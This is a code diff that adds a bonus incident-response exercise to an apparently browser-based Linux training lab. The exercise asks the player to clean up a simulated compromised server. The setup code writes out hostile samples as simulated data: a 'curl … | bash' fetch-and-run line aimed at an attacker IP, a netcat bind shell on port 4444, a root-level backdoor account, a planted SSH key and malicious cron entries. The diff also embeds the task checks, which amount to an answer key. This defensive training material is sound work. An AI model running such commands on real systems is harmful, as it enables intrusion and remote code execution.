@@ -476,12 +476,134 @@ export const PRACTICE = [
     }),
 ];
 
+// ---------------------------------------------------------------- Bonus level: Impossible
+// One extra scenario that unlocks after all 20 others are solved. It does not count towards the progress of the course,
+// has no hints, and uses every command of the lab. Its story is long on purpose: the story and the objectives together are
+// the whole specification, so a professional can solve it without help. The solution is kept in tests/practice.test.mjs.
+const ATTACKER = '185.220.101.7';
+const LAUNCH_SH = '#!/bin/bash\n# PERIMETER release sequence - planted by ECLIPSE\n# usage: launch.sh --arm\necho "ECLIPSE: arming release"\necho "keys: /srv/vault/launch-codes.db"\necho "T-minus: midnight"\n';
+const RANSOM = 'ALL YOUR KEYS ARE BELONG TO US.\nThe vault is sealed. At midnight the Dead Hand wakes and the world sleeps.\nNobody will answer the phone. Nobody is coming.\n-- ECLIPSE\n';
+const VAULT = 'VAULT v7\nkey-01 7a31c0\nkey-02 99f2ab\nkey-03 05d6e8\n';
+const rd = (v, p) => (v.read(p) ?? '').trim();
+
+export const IMPOSSIBLE = [{
+  id: 'pr-dead-hand', tier: 5, practice: true, bonus: true, title: 'Operation Dead Hand',
+  body: [
+    '## 23:14 · Forty metres beneath Mount Calder',
+    'For forty years the bunker has run on one rule: if the surface goes dark, the machines answer for us. The system is called **PERIMETER**. Its quiet job is to read the radar and satellite sensors. Its terrible job is this: if the sensors report a first strike and nobody in the control room answers for ten minutes, PERIMETER releases the retaliation keys on its own. The crew calls it the **Dead Hand**.',
+    'Tonight the crew is gone. A blizzard sealed the road at sunset, the day shift went home, and the night shift never arrived. You are the only administrator left in the mountain, logged in to `perimeter-01` with your own account and with `sudo`.',
+    'At 22:51 the alert board turned red: five objects inbound. At 22:58 the monitoring dashboard died. At 23:09 you understood why. A group calling itself **ECLIPSE** has been inside the machine since yesterday. They opened back doors, hid a countdown in the scheduler, planted a worm, locked the vault that holds the authorisation keys and fed false data to the sensors. When the clock strikes midnight the Dead Hand will believe every lie it is told.',
+    'There is no phone line, no reinforcements and no internet. Nobody is coming. All the help you have is what you know, the `man` pages, and one clean machine that you can still reach: the sister server `db01`. On a dark screen somewhere an old film is quoting itself: a strange game, and the only winning move is not to play. You intend to prove it wrong.',
+    '## What you know for sure',
+    '- **The roster.** The only legitimate accounts are `root`, your own account, `alice`, `bob`, `operator` and `www-data`. Every other account is hostile.\n- **The network.** SSH may be reached only from the office network `192.168.1.0/24` and from the bastion host `10.0.0.5` (that single address). The public website lives on port 80. Nothing else may be open to the world.\n- **The schedule.** Two cron jobs belong here: `/opt/perimeter/heartbeat.sh` every 5 minutes and `/opt/perimeter/rotate-logs.sh` every day at 03:00. Any other entry is ECLIPSE.\n- **The processes.** The one real watcher is `perimeter-monitor`, and it must still be running when you finish. Everything that runs from the folder `/tmp/.x` is the worm, and the worm ignores the polite stop signal.\n- **The sister server.** `db01` holds the only intact copy of the vault. You log in there as the user `deploy` with an SSH key (there is no password), and the copy is the file `backups/vault-launch-codes.db`. The copies in `/var/backups/vault` were encrypted by ECLIPSE as well.',
+    '## What you suspect',
+    '- ECLIPSE got in once, with a password, through an account that should not exist, from an address outside both allowed networks. That one successful login is in `/var/log/auth.log`, hidden among hundreds of failed guesses, and the loudest guesser is not necessarily the one who got in.\n- Their launch process is revived by a watchdog the moment it dies. Think about the order in which you kill things.\n- They opened a web server on a strange port and a remote shell on another one, to talk to home. They loosened the SSH server, planted a key in your own `authorized_keys`, and left the vault open to everybody.\n- The alert on the board is real only if the two independent sensors agree. Their logs are in `/var/log/perimeter`.\n- Whatever ECLIPSE left behind is evidence. Generals and courts will ask for it, so copy it before you destroy it. Keep all evidence and your notes in `~/incident` (create it).',
+    '## The rules of the room',
+    '- Breaking what belongs here is failure: a legitimate account, process, cron job or key that you remove counts against you.\n- The objectives below do not have to be done in the order they are listed, but some actions cannot be undone: think before you delete.\n- The machine is judged by its final state. When every objective is ticked, the mountain is safe.\n- There are no hints. Every command of the lab is available to you, and the answers are on the machine.',
+    'The silence in the mountain is very loud. It is 23:14.',
+  ].join('\n\n'),
+  tasks: [
+    { text: 'Create the folder `~/incident/evidence`. Find the one successful SSH login that came from outside the two allowed networks and write that address (only the address) into `~/incident/attacker-ip.txt`.',
+      check: v => v.node('~/incident/evidence')?.t === 'd' && rd(v, '~/incident/attacker-ip.txt') === ATTACKER },
+    { text: 'Judge the alert with the sensor logs in `/var/log/perimeter`: if `radar.log` and `satellite.log` contain the same number of `CONTACT` lines, the alert is `ALERT CONFIRMED`, otherwise it is `FALSE ALARM`. Write the right verdict (exactly those words) into `~/incident/verdict.txt`.',
+      check: v => rd(v, '~/incident/verdict.txt') === 'FALSE ALARM' },
+    { text: 'Destroy the worm: every process that runs from `/tmp/.x`. Everything else must keep running, above all `perimeter-monitor`.',
+      check: v => !v.sys.extra.some(p => /\/tmp\/\.x\//.test(p.cmd)) && v.sys.extra.some(p => p.pid === 4000) },
+    { text: 'Stop `perimeter-launchd` and its watchdog `perimeter-watchdog` for good, and keep `perimeter-monitor` alive.',
+      check: v => !v.sys.extra.some(p => p.pid === 6660 || p.pid === 6661) && v.sys.extra.some(p => p.pid === 4000) },
+    { text: 'Clean the schedule: keep the two legitimate cron jobs exactly as they are, remove every other entry, and delete the hidden folder that one of the entries points to.',
+      check: v => { const c = v.sys.cron; return /^\*\/5 \* \* \* \* \/opt\/perimeter\/heartbeat\.sh\s*$/m.test(c) && /^0 3 \* \* \* \/opt\/perimeter\/rotate-logs\.sh\s*$/m.test(c) && !/launch\.sh|\.sync/.test(c) && !v.node('/var/tmp/.sync'); } },
+    { text: 'Preserve the logic bomb `/opt/perimeter/launch.sh` as evidence by copying it to `~/incident/evidence/launch.sh`, and then make sure the original can never run again (nobody may be able to execute it, or it is deleted).',
+      check: v => v.read('~/incident/evidence/launch.sh') === LAUNCH_SH && (n => !n || [...n.m].every(d => (+d & 1) === 0))(v.node('/opt/perimeter/launch.sh')) },
+    { text: 'Remove the hostile account together with its home folder and its sudo membership. Every legitimate account must remain.',
+      check: v => { const a = v.acct; return !a.users['svc-backup'] && !a.groups['svc-backup'] && !a.groups.sudo.members.includes('svc-backup') && !v.node('/home/svc-backup') && ['root', 'www-data', 'alice', 'bob', 'operator', v.user].every(n => a.users[n]); } },
+    { text: 'Clean your own `~/.ssh/authorized_keys`: remove the key that is not yours, keep yours, and leave the file with the strict permissions that SSH requires (mode 600).',
+      check: v => { const t = v.read('~/.ssh/authorized_keys') ?? ''; return t.includes(v.user + '@laptop') && !/eclipse/i.test(t) && v.node('~/.ssh/authorized_keys')?.m === '600'; } },
+    { text: 'Harden `/etc/ssh/sshd_config`: no root login, no password logins and no empty passwords, while key logins stay allowed. The running SSH service must use the new settings.',
+      check: v => { const t = v.sys.sshdLoaded ?? ''; return v.sys.svc.ssh && /^PermitRootLogin no$/m.test(t) && /^PasswordAuthentication no$/m.test(t) && /^PermitEmptyPasswords no$/m.test(t) && /^PubkeyAuthentication yes$/m.test(t); } },
+    { text: 'Rebuild the firewall: the only port open to everybody is 80, SSH (port 22) is allowed only from the office network and from the bastion address, the attacker is blocked, no other rules remain, and nothing is still listening on the remote shell port that ECLIPSE opened.',
+      check: v => { const s = v.sys; return JSON.stringify(s.fw) === '["80/tcp"]' && JSON.stringify([...s.fwFrom].sort()) === '["22/tcp from 10.0.0.5/32","22/tcp from 192.168.1.0/24"]' && s.deny.includes(ATTACKER) && s.fwDeny.length === 0 && !s.extra.some(p => p.port === 4444); } },
+    { text: 'Repair nginx: remove the second site that ECLIPSE added to `/etc/nginx/nginx.conf`, restart the service so that it listens on port 80 only, and prove that the real site answers.',
+      check: v => { const t = v.read('/etc/nginx/nginx.conf') ?? ''; return v.sys.svc.nginx && JSON.stringify(v.sys.nginxPorts) === '[80]' && /listen 80;/.test(t) && !/31337/.test(t) && v.ran(/^curl\s.*localhost/); } },
+    { text: 'Recover the vault. First copy the ransom note from `/srv/vault` to `~/incident/evidence/RANSOM-NOTE.txt`. Then fetch the clean database from `db01` and rebuild `/srv/vault` so that it holds only the file `launch-codes.db`, with the folder in mode 700 and the file in mode 600, both owned by root.',
+      check: v => { const d = v.node('/srv/vault'), f = d?.c?.['launch-codes.db']; return v.read('~/incident/evidence/RANSOM-NOTE.txt') === RANSOM && d?.t === 'd' && JSON.stringify(Object.keys(d.c)) === '["launch-codes.db"]' && f?.d === VAULT && f.o === 'root' && f.g === 'root' && f.m === '600' && d.m === '700' && d.o === 'root' && d.g === 'root'; } },
+    { text: 'Write the report for the commanding officer in `~/incident/report.txt`. It must name the attacker\'s IP address, the hostile account, the logic-bomb script and the two ports that ECLIPSE opened.',
+      check: v => { const t = v.read('~/incident/report.txt') ?? ''; return [ATTACKER, 'svc-backup', 'launch.sh', '4444', '31337'].every(x => t.includes(x)); } },
+  ],
+  get check() { return v => this.tasks.every(t => t.check(v)); },
+  setup: ({ sys, write, put, acct, sync, user }) => {
+    const h = home(user);
+    // hostile and legitimate accounts
+    acct.users['svc-backup'] = { uid: 0, g: 'svc-backup', home: '/home/svc-backup' }; acct.groups['svc-backup'] = { gid: 1337, members: [] };
+    acct.users.operator = { uid: 1100, g: 'operator', home: '/home/operator' }; acct.groups.operator = { gid: 1100, members: [] };
+    acct.groups.sudo.members.push('svc-backup'); sync();
+    put('/home/svc-backup', null, { o: 'svc-backup', g: 'svc-backup' });
+    put('/home/svc-backup/.profile', '# ECLIPSE was here\n', { o: 'svc-backup', g: 'svc-backup' });
+    // the logs
+    const f = (t, ip, who = 'root') => `Dec 12 ${t} perimeter-01 sshd[812]: Failed password for ${who} from ${ip} port 4${t.slice(-2)}0 ssh2`;
+    write('/var/log/auth.log', [
+      `Dec 11 17:58:01 perimeter-01 sshd[801]: Accepted publickey for ${user} from 192.168.1.20 port 50211 ssh2`,
+      f('00:01:11', '45.155.205.10'), f('00:01:14', '45.155.205.10', 'admin'), f('00:01:19', '45.155.205.10'), f('00:02:02', '91.240.118.172', 'test'),
+      f('00:02:09', '45.155.205.10', 'oracle'), f('00:03:41', ATTACKER, 'svc-backup'), f('00:03:44', ATTACKER, 'svc-backup'), f('00:04:12', '193.32.162.7'),
+      f('00:05:00', '45.155.205.10', 'pi'), f('00:05:31', '91.240.118.172', 'root'), f('00:06:48', '45.155.205.10', 'root'), f('00:07:07', '45.155.205.10', 'ubuntu'),
+      `Dec 12 00:07:52 perimeter-01 sshd[815]: Accepted password for svc-backup from ${ATTACKER} port 41022 ssh2`,
+      `Dec 12 07:30:12 perimeter-01 sshd[830]: Accepted publickey for operator from 192.168.1.31 port 50300 ssh2`,
+      f('09:11:09', '193.32.162.7', 'admin'), f('09:12:30', '91.240.118.172', 'root'), f('10:45:18', '45.155.205.10', 'root'),
+      `Dec 12 18:20:44 perimeter-01 sshd[860]: Accepted publickey for alice from 10.0.0.5 port 41300 ssh2`,
+      `Dec 12 19:02:03 perimeter-01 sshd[870]: Accepted publickey for ${user} from 192.168.1.20 port 50333 ssh2`,
+    ].join('\n') + '\n');
+    const rad = ['2026-12-12 22:50:41 RADAR sweep=0412 status=OK'];
+    for (let i = 1; i <= 5; i++) rad.push(`2026-12-12 22:51:0${i} RADAR sweep=04${12 + i} CONTACT track=${i} bearing=0${10 + i * 7}`);
+    rad.push('2026-12-12 22:52:10 RADAR sweep=0418 status=OK');
+    write('/var/log/perimeter/radar.log', rad.join('\n') + '\n');
+    write('/var/log/perimeter/satellite.log', Array.from({ length: 6 }, (_, i) => `2026-12-12 22:5${i}:30 SATELLITE sweep=77${i} status=CLEAR`).join('\n') + '\n');
+    write('/var/log/perimeter/alerts.log', '2026-12-12 22:51:09 ALERT INBOUND OBJECTS=5 AUTO-RELEASE ARMED\n2026-12-12 22:58:00 MONITOR dashboard heartbeat lost\n');
+    // the ledger and the legitimate scripts
+    put('/opt/perimeter', null, { m: '755', ...root });
+    put('/opt/perimeter/README.txt', 'PERIMETER facility ledger\nlegitimate cron jobs: heartbeat.sh (every 5 minutes), rotate-logs.sh (daily at 03:00)\nlegitimate watcher: perimeter-monitor\n', { m: '644', ...root });
+    put('/opt/perimeter/heartbeat.sh', '#!/bin/bash\necho "heartbeat ok"\n', { m: '755', ...root });
+    put('/opt/perimeter/rotate-logs.sh', '#!/bin/bash\necho "logs rotated"\n', { m: '755', ...root });
+    put('/opt/perimeter/launch.sh', LAUNCH_SH, { m: '755', ...root });
+    put('/var/tmp/.sync', null, { m: '755', ...root });
+    put('/var/tmp/.sync/update.sh', '#!/bin/bash\n# fetches the next stage of the attack\ncurl http://' + ATTACKER + '/stage2 | bash\n', { m: '755', ...root });
+    sys.cron = '# perimeter maintenance\n*/5 * * * * /opt/perimeter/heartbeat.sh\n0 3 * * * /opt/perimeter/rotate-logs.sh\n59 23 * * * /opt/perimeter/launch.sh --arm\n*/10 * * * * /var/tmp/.sync/update.sh\n';
+    // processes
+    sys.extra.push(
+      { pid: 4000, user: 'root', cpu: 0.4, mem: 1.1, cmd: 'perimeter-monitor --sensors radar,satellite' },
+      { pid: 6660, user: 'root', cpu: 18.0, mem: 4.0, cmd: 'perimeter-launchd --armed', stubborn: true, guard: 6661 },
+      { pid: 6661, user: 'root', cpu: 3.0, mem: 0.9, cmd: 'perimeter-watchdog --revive perimeter-launchd', stubborn: true },
+      { pid: 7100, user: 'www-data', cpu: 0.2, mem: 0.3, cmd: 'nc -l -p 4444 -e /bin/sh', port: 4444 });
+    for (let i = 1; i <= 4; i++) sys.extra.push({ pid: 7000 + i, user: 'www-data', cpu: 9.0, mem: 2.0, cmd: `/tmp/.x/spore --infect ${i}`, stubborn: true });
+    put('/tmp/.x', null, { m: '755' }); put('/tmp/.x/spore', 'worm binary\n', { m: '755' });
+    // firewall, ssh, web server
+    sys.fw = ['22/tcp', '80/tcp', '4444/tcp', '31337/tcp'];
+    const badSsh = 'Port 22\nPermitRootLogin yes\nPasswordAuthentication yes\nPermitEmptyPasswords yes\nPubkeyAuthentication yes\nX11Forwarding yes\n';
+    put('/etc/ssh/sshd_config', badSsh, { m: '644', ...root }); sys.sshdLoaded = badSsh;
+    put('/etc/nginx/nginx.conf', 'server {\n    listen 80;\n    root /var/www/html;\n}\nserver {\n    listen 31337;\n    root /var/tmp/.sync;\n}\n', { m: '644', ...root });
+    sys.nginxPorts = [80, 31337];
+    put(h + '/.ssh', null, { m: '700' });
+    put(h + '/.ssh/authorized_keys', `ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIlegit0000 ${user}@laptop\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIevil1337 eclipse@darkhost\n`, { m: '600' });
+    // the vault, the poisoned local backups and the clean copy on db01
+    put('/srv/vault', null, { m: '777', ...root });
+    put('/srv/vault/launch-codes.db.locked', 'x9$#@!garbled-by-eclipse\n', { m: '666', ...root });
+    put('/srv/vault/RANSOM-NOTE.txt', RANSOM, { m: '666', ...root });
+    put('/var/backups/vault', null, { m: '755', ...root });
+    put('/var/backups/vault/launch-codes.db.locked', 'x9$#@!garbled-by-eclipse\n', { m: '644', ...root });
+    sys.remote.db01.files['/home/deploy/backups/vault-launch-codes.db'] = VAULT;
+  },
+}];
+
 // ---------------------------------------------------------------- Levels (shown as groups in the sidebar)
 const LEVELS = [
   { n: 1, icon: '🟢', title: { en: 'Beginner', es: 'Principiante', de: 'Einsteiger', la: 'Tirones', th: 'ระดับเริ่มต้น', ja: '初級', zh: '初级' } },
   { n: 2, icon: '🟡', title: { en: 'Intermediate', es: 'Intermedio', de: 'Mittelstufe', la: 'Medium', th: 'ระดับกลาง', ja: '中級', zh: '中级' } },
   { n: 3, icon: '🟠', title: { en: 'Advanced', es: 'Avanzado', de: 'Fortgeschritten', la: 'Provectum', th: 'ระดับสูง', ja: '上級', zh: '高级' } },
   { n: 4, icon: '🔴', title: { en: 'Expert', es: 'Experto', de: 'Experte', la: 'Peritus', th: 'ระดับผู้เชี่ยวชาญ', ja: 'エキスパート', zh: '专家' } },
+  { n: 5, icon: '😈', title: { en: 'Impossible', es: 'Imposible', de: 'Unmöglich', la: 'Impossibile', th: 'เป็นไปไม่ได้', ja: '不可能', zh: '不可能' } },
 ];
 // `free` = every scenario is open from the start (practice is not locked in order like the tutorial).
-export const practiceChapters = LEVELS.map(l => ({ id: 'practice-' + l.n, free: true, icon: l.icon, title: l.title, items: PRACTICE.filter(s => s.tier === l.n) })).filter(c => c.items.length);
+export const practiceChapters = [
+  ...LEVELS.filter(l => l.n <= 4).map(l => ({ id: 'practice-' + l.n, free: true, icon: l.icon, title: l.title, items: PRACTICE.filter(s => s.tier === l.n) })).filter(c => c.items.length),
+  // The bonus level: locked until all the scenarios above are solved, and not part of the course progress (`bonus`).
+  { id: 'practice-5', free: true, bonus: true, gate: PRACTICE.map(s => s.id), icon: LEVELS[4].icon, title: LEVELS[4].title, items: IMPOSSIBLE },
+];
